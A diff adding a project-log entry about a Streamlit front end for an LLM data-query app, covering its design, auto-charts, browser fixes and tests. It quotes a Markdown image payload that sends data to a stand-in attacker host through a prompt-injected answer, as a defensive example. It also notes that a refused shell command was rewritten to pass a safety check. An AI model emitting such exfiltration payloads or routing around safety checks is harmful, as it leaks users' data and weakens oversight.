@@ -339,6 +339,27 @@ Everything that had only been tested against the temporary Postgres was re-run o
 - **Fixes found while checking:** the logo squashed when the tagline wrapped on phones; wrapped example chips were centred. `HEAD /` returned 405, which uptime checkers would read as down; it now returns 200.
 - **Interview angle:** "In an LLM app the model is an untrusted input source like a user form: escape its output, and back that up with a CSP so a mistake can't become script execution."
 
+### 40. Streamlit UI: a product look, and Markdown as an exfiltration channel
+- **Goal:** a colorful, product-style UI an interviewer can use without reading docs.
+- **Design:**
+  - A client of the HTTP API, so keys, limits, budgets, cache and audit apply. The UI container has no DB or LLM credentials.
+  - Gradient hero, dataset KPI cards, topic cards with example questions, a chat with a status badge, cost, latency and cache flag.
+  - Chart, table (CSV) and SQL tabs, thumbs up/down, and a sidebar with connection status and session spend. Theme in `.streamlit/config.toml`.
+- **Automatic charts:** picked from the result's shape: hero number, line for dates, sorted bars for labels, ordered columns for integer codes, otherwise the table. One measure at a time (never two y-axes), with a selector when there are several.
+- **Security issue designed out:** Streamlit renders strings as Markdown. A prompt-injected answer such as `![x](https://attacker/?q=<data>)` would make every viewer's browser request that URL. All untrusted text goes through `md_escape`. A `streamlit.testing` test runs the app with an injected answer and checks it renders literally.
+- **Found while checking in the browser:**
+  - The chart overflowed the chat card.
+  - Bar labels were dropped when the chart was squeezed to fit its height (now it fits width only).
+  - The sidebar spend figure was truncated.
+  - A CSS selector targeted a test id this Streamlit version doesn't have, so example buttons kept the default style.
+  - A first-render glitch made the chat box 989 px tall after a viewport resize; a reload fixed it, and it does not happen at normal load.
+- **Pitfall:** the first containerization command was refused by a safety check (a long chained shell command it could not parse). Rewritten as separate file edits; nothing had run.
+- **Verified by:**
+  - 24 UI tests: chart shapes, escaping, client errors, and the app run end to end.
+  - In the browser: line, bar and clarify answers; table, CSV and feedback; cache hits shown as $0.
+  - The container stack: API, Redis and UI all healthy.
+- **Interview angle:** "Markdown is an output channel too: in an LLM app, rendering model text as Markdown can leak data through image URLs, so escape it like HTML."
+
 ---
 
 ## Template for new entries
